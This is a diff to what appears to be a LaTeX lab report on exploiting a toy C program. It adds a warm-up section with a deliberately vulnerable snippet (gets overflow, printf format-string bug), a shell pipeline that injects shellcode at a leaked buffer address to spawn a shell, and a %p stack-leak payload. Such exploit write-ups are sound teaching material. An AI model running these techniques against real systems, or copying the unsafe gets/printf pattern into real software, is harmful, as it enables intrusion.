@@ -89,6 +89,46 @@ uid=1000(loading) gid=1000(loading) groups=1000(loading),...
 loading
 \end{lstlisting}
 
+\begin{figure}[H]
+  \centering
+  \fbox{\rule{0pt}{4cm}\rule{0.85\textwidth}{0pt}}
+  \caption{Terminal showing the \texttt{pwm} stack-smashing exploit spawning a shell and executing \texttt{id} and \texttt{whoami}}
+  \label{fig:exploit_pwm}
+\end{figure}
+
+\subsection{Warm-up: \texttt{hello}}
+
+Before tackling \texttt{pwm}, the same shellcode was tested on a simpler single-shot program \texttt{hello.c} that has both vulnerabilities but no loop, making the mechanics easier to verify.
+
+\begin{lstlisting}[language=C]
+char name[128];
+printf("%p\n", name);   /* buffer address printed */
+gets(name);             /* reads unlimited bytes */
+printf(name);           /* format string vulnerability */
+\end{lstlisting}
+
+\noindent Stack layout: \texttt{name[128]} + saved FP (8 B) + saved RIP (8 B), so \texttt{fp\_offset = 128}. The address is printed at startup and changes each run. Exploit:
+
+\begin{lstlisting}
+ADDR=$(./nr.sh ./hello < /dev/null | head -1)
+{ python3 sc_xploit.py sc_x86_64.bin "$ADDR" 128 20;
+  echo "id"; echo "whoami"; } | ./nr.sh ./hello
+\end{lstlisting}
+
+\begin{lstlisting}
+uid=1000(loading) gid=1000(loading) groups=1000(loading),...
+loading
+\end{lstlisting}
+
+\noindent Because \texttt{hello} is a one-shot program (no loop), there is no need for a \texttt{quit} command to trigger the return -- \texttt{main} simply returns after the two \texttt{printf} calls.
+
+\begin{figure}[H]
+  \centering
+  \fbox{\rule{0pt}{4cm}\rule{0.85\textwidth}{0pt}}
+  \caption{Terminal showing the \texttt{hello} warm-up exploit with \texttt{fp\_offset = 128}}
+  \label{fig:exploit_hello}
+\end{figure}
+
 \subsection{Vulnerability 2: Format string information leak}
 
 The format string vulnerability in \texttt{pwm\_handle\_command} leaks stack values when a user passes \texttt{\%p.\%p.\%p.\%p.\%p} as an argument:
@@ -98,6 +138,13 @@ The format string vulnerability in \texttt{pwm\_handle\_command} leaks stack val
 \end{lstlisting}
 
 This leaks stack addresses. Combined with the \texttt{gets} overflow, an attacker can first call the format string path to recover the actual buffer address (defeating ASLR if it were enabled), then construct the overflow payload with the leaked address.
+
+\begin{figure}[H]
+  \centering
+  \fbox{\rule{0pt}{3cm}\rule{0.85\textwidth}{0pt}}
+  \caption{Format string leak: passing \texttt{\%p.\%p.\%p.\%p.\%p} as a command argument leaks stack pointers}
+  \label{fig:format_string_leak}
+\end{figure}
 
 \subsection{Protection mechanisms}
 
